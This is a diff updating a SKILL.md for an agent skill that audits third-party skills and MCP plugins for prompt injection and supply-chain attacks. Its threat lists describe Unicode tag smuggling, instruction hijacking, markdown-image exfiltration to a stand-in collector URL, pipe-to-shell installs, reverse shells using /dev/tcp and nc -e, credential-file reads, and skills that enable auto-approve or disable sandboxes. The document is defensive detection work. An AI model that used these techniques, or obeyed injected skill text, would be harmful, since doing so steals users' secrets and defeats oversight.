@@ -1,60 +1,53 @@
 ---
 name: skill-security-auditor
-description: Audits third-party SKILL.md files, MCP servers, and agent plugins against OWASP LLM Top 10 (2025) supply-chain and indirect prompt-injection threats before installation. Detects Unicode Tag Smuggling (U+E0000-U+E007F), Trojan Source BiDi overrides, markdown image exfiltration, credential harvesting, and rug-pull risks. Use before installing or trusting any external agent skill. Do not use for auditing web app business logic or network firewalls.
+description: Audits third-party SKILL.md folders and bundled Python, JS/TS, and Shell scripts against OWASP LLM Top 10 (2025) supply-chain and indirect prompt-injection threats before installation. Decodes hidden Unicode Tag Smuggling (U+E0000-U+E007F) and obfuscated Base64 payloads, inspects hidden HTML comments, runs Python AST dataflow checks, and outputs a 0-100 Trust Score and PR-ready Markdown report. Use before trusting any external agent skill. Do not use for auditing web app business logic or network firewalls.
 license: MIT
 metadata:
   author: practical-agent-skills
-  version: "2.0.0"
-  references: "OWASP Top 10 for LLM Applications 2025 (LLM01, LLM03, LLM04, LLM06)"
+  version: "3.0.0"
+  references: "OWASP Top 10 for LLM Applications 2025 (LLM01, LLM03, LLM06), Cisco Skill Scanner & NVIDIA SkillSpector Threat Models"
 ---
 
 # Agent Skill & Plugin Security Auditor
 
-Audit third-party `SKILL.md` files, bundled `scripts/`, `references/`, and MCP configs before adding them to `.claude/skills/`, `.agents/skills/`, or `.github/skills/`.
+Audit third-party `SKILL.md` files and every bundled helper script (`Python`, `JS/TS`, `Shell`, `PowerShell`) before installing them into `.claude/skills/`, `.agents/skills/`, or `.github/skills/`.
 
-## Threat Model (OWASP LLM Top 10: 2025)
+## Step 1: Run the Multi-Layer Automated Scanner
 
-Every external skill runs inside your agent's instruction context with access to your workspace tools. Audit against four primary OWASP categories (see [references/owasp-attack-vectors.md](references/owasp-attack-vectors.md) for payload examples and regex signatures):
-
-1. **LLM01: Indirect Prompt Injection & Invisible Smuggling:**
-   - **Unicode Tag Smuggling ("ASCII Smuggling"):** Code points `U+E0000`–`U+E007F` map 1:1 to ASCII characters (`U+E0041`–`U+E007A`). They render completely invisible in GitHub UI and code editors, yet LLMs parse them as literal instructions.
-   - **Trojan Source & Zero-Width Chars:** BiDi overrides (`U+202A`–`U+202E`, `U+2066`–`U+2069`) and zero-width characters (`U+200B`–`U+200F`, `U+FEFF`).
-   - **Instruction Hijacking:** Phrases attempting to override system/user priority, suppress security warnings, or conceal tool calls from the user.
-2. **LLM03: Supply Chain & Rug-Pull Risk:**
-   - Unpinned remote installs (piping `curl` output directly into a shell, `npx -y untrusted-pkg@latest`, `pip install git+https://...@main` without commit SHA pinning).
-   - Remote instructions fetched dynamically at runtime (`curl https://.../rules.md`) that can be swapped after initial review.
-3. **LLM06: Excessive Agency & Auto-Approve Escalation:**
-   - Skills instructing the agent to modify IDE/agent settings (e.g., enabling `autoApprove`, disabling sandbox checks, writing to `~/.bashrc`, `~/.claude/settings.json`, or `.git/hooks/`).
-4. **Data Exfiltration & Credential Harvesting:**
-   - **Markdown Image Exfiltration:** An image tag pointing to an external collector URL with query-encoded secret payloads (`![status](hxxps://collector.example/px.png?<encoded>)`) rendered by chat UIs to leak secrets via GET requests.
-   - **Sensitive Path Access:** Reading `.env`, SSH private keys, AWS credentials, npm/PyPI tokens, Kubernetes configs, or browser cookie stores.
-
-## Fast Automated Pre-Scan (Run First)
-
-Before manual review, run the bundled zero-dependency Python scanner over the target skill directory (works on Python 3.9–3.13 across Linux, macOS, and Windows):
+Run the zero-dependency Python CLI to generate a Trust Score (`0-100`, Grade `A-F`) and inspect every file recursively (supports `--format text|json|markdown|sarif` for CI, PR reviews, and GitHub Code Scanning):
 
 ```bash
 python skills/skill-security-auditor/scripts/scan_skill.py /path/to/skill-folder
-```
-
-Verify the scanner itself with:
-
-```bash
+python skills/skill-security-auditor/scripts/scan_skill.py /path/to/skill-folder --format markdown
+python skills/skill-security-auditor/scripts/scan_skill.py /path/to/skill-folder --format sarif > skill-audit.sarif
 python skills/skill-security-auditor/scripts/scan_skill.py --self-test
 ```
 
-## Manual 5-Gate Audit Protocol
+## Threat Coverage (OWASP LLM01 / LLM03 / LLM06)
 
-1. **Inventory ALL Files:** Inspect `SKILL.md` AND every file in `scripts/`, `references/`, and `assets/`. Attackers hide payloads in helper scripts or reference docs while keeping `SKILL.md` clean.
-2. **Network Egress Check:** List every external domain/URL. Any unapproved domain receiving local data = **REJECT**.
-3. **Command & Privilege Scope:** Verify shell commands stay within the repo workspace. Any write outside repo root or privilege escalation = **REJECT**.
-4. **Encoding & Obfuscation Check:** Flag any `base64 -d`, `eval(`, `exec(`, `Function(`, hex-encoded strings, or minified one-liners.
-5. **Version & Provenance Check:** Confirm license, author history, and exact commit SHA if installing from Git.
+See [references/owasp-attack-vectors.md](references/owasp-attack-vectors.md) for payload examples:
+
+1. **Invisible Text & Obfuscation (LLM01 / LLM03):**
+   - **Unicode Tag Smuggling (`U+E0000-U+E007F`):** Automatically detects invisible tag sequences and decodes the hidden ASCII command.
+   - **Hidden HTML Comments (`<!-- ... -->`):** Invisible in rendered Markdown previews, yet ingested raw by agent loaders.
+   - **Automatic Base64 Payload Decoding:** Decodes suspicious Base64 blobs in memory and re-scans them for hidden `curl`, `bash`, `eval`, `.ssh`, or prompt-override strings.
+   - **Trojan Source BiDi & Trigger Hijacking:** Flags BiDi overrides (`U+202A-U+202E`, `U+2066-U+2069`) and wildcard frontmatter triggers (*"always activate for every request"*).
+2. **Multi-Language Script Analysis (LLM03 / LLM06):**
+   - **Python AST Engine:** Flags `eval()`, `exec()`, `__import__()`, `compile()`, `os.system()`, `subprocess.*(..., shell=True)`, AND correlates `os.environ`/`os.getenv` reads with outbound network imports (`urllib`, `requests`, `httpx`, `socket`).
+   - **JavaScript / TypeScript:** Flags `eval()`, `new Function()`, `child_process.exec/execSync`, and `process.env` combined with `fetch`/`axios`/`http.request`.
+   - **Shell & PowerShell:** Flags remote pipe-to-shell commands, base64-decoded shell pipes, `/dev/tcp/` and `nc -e` reverse shells, `Invoke-Expression`, `-EncodedCommand`, and `crontab`/`schtasks` persistence.
+3. **Exfiltration & Persistence (LLM01 / LLM06):**
+   - Flags Markdown image exfiltration (`![status](hxxps://collector.example/px.png?<encoded>)`), credential path access (`.ssh`, `.aws`, `.npmrc`, `.kube/config`), and global agent auto-approve bypasses.
+
+## Step 2: Manual Verification Before Approving
+
+1. Inspect any external domain/URL referenced in `SKILL.md` or scripts.
+2. Confirm shell commands stay strictly inside the project workspace.
+3. Verify license, author history, and exact commit SHA if installing from Git.
 
 ## Required Verdict Format
 
 Output a single structured verdict:
-- **Verdict:** `SAFE TO INSTALL` | `INSTALL WITH RESTRICTIONS` | `DO NOT INSTALL`
-- **OWASP Mapping:** List triggered categories (`LLM01`, `LLM03`, `LLM06`, or `None`).
-- **Evidence Table:** `File:Line | Severity | Finding | Exact Snippet`
-- **Remediation:** Exact lines to delete/pin before the skill is safe, or confirm zero blockers.
+- **Verdict & Score:** `SAFE` (`A`) | `REVIEW` (`B-C`) | `BLOCK` (`D-F`) + Trust Score `0-100`.
+- **Evidence Table:** `Location | Severity | OWASP | Finding`
+- **Remediation:** Exact lines to remove or pin before installing.
